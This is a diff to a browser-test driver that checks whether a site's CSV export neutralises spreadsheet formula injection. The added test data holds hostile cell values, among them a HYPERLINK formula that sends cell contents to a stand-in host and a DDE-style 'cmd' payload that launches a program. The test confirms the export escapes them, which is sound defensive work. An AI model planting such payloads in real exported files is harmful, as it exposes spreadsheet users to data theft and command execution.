@@ -4,8 +4,7 @@
 //   node web-tests/hostile_study_driver.mjs ANSWERS STUDIES ROOT_DIR IMAGE
 // How it works: TestStudy's two panels are served with lines added that keep the port their frame was handed, so a test
 // sends over it whatever it likes, past the library the sandbox gives a study; the sandbox and the page are the site's own.
-import path from "node:path";
-import { check, download, expecting, folderImages, frames, holdImages, idle, look, openFromDrive, panel, standIn, testStudyFile, until } from "./world.mjs";
+import { check, download, expecting, folderImages, holdImages, idle, look, openFromDrive, panel, standIn, testStudyFile, until } from "./world.mjs";
 
 const [answers, studies, rootDir, image] = process.argv.slice(2);
 const { w, ROOT, root, studyFile, open, done } = await standIn({ answers, studies, rootDir, rooted: true });
@@ -24,7 +23,7 @@ globalThis.asks = (t, p = {}) => new Promise((ok) => { const id = ++ids; port.ad
 `;
 // the summary's watches nothing, so what it asks to watch is for the test to say
 const summary = PORT + `export function mount(shell) {
-  shell.tables.set([{ key: "own", label: "Own (CSV)", suffix: "_own.csv", head: () => ["a"], rows: () => [[1]] }]);
+  shell.tables.set([{ key: "own", label: "Own (CSV)", suffix: "_own.csv", head: () => globalThis.rows[0], rows: () => globalThis.rows.slice(1) }]);
 }`;
 // a button of the page's own, no part of any study, as what an action of the study's names
 const actions = [{ id: "steal", label: "Steal", keys: ["KeyJ"], kind: "press", legend: true, when: ["go"], control: "#analysis-dl" }];
@@ -101,6 +100,16 @@ await expecting(/ignored a message: tables/, async () => {
     check(await offered() === "_own.csv,_own.csv", `tables saved as ${JSON.stringify(suffix)} are refused, those offered as they were`, await offered());
   }
 });
+
+// ---- what its table holds: text, in the program that opens it too, which would run one that begins as a formula
+{
+  const rows = [["=HYPERLINK(\"http://x.example/?\"&A1)", "+1+cmd|' /C calc'!A0", "-2+3", "@SUM(1)", "\t=1"], ["-2.5", "-", "+4e-3", "a=b", -7]];
+  await look(sums, (rows) => { globalThis.rows = rows; }, rows);
+  await says(sums, "tables", { tables: [{ key: "own", label: "Own (CSV)", suffix: "_own.csv" }, { key: "two", label: "Two (CSV)", suffix: "_two.csv" }] });
+  await page.click("#analysis-dl");
+  const { text } = await download(page, () => page.click('#analysis-dl-menu [data-key="own"]'));
+  check(text === `"'=HYPERLINK(""http://x.example/?""&A1)",'+1+cmd|' /C calc'!A0,'-2+3,'@SUM(1),'\t=1\n-2.5,-,+4e-3,a=b,-7`, "a word that would be a formula is saved as a word, a number and any other as it is", text);
+}
 
 await page.context().close();
 await done();
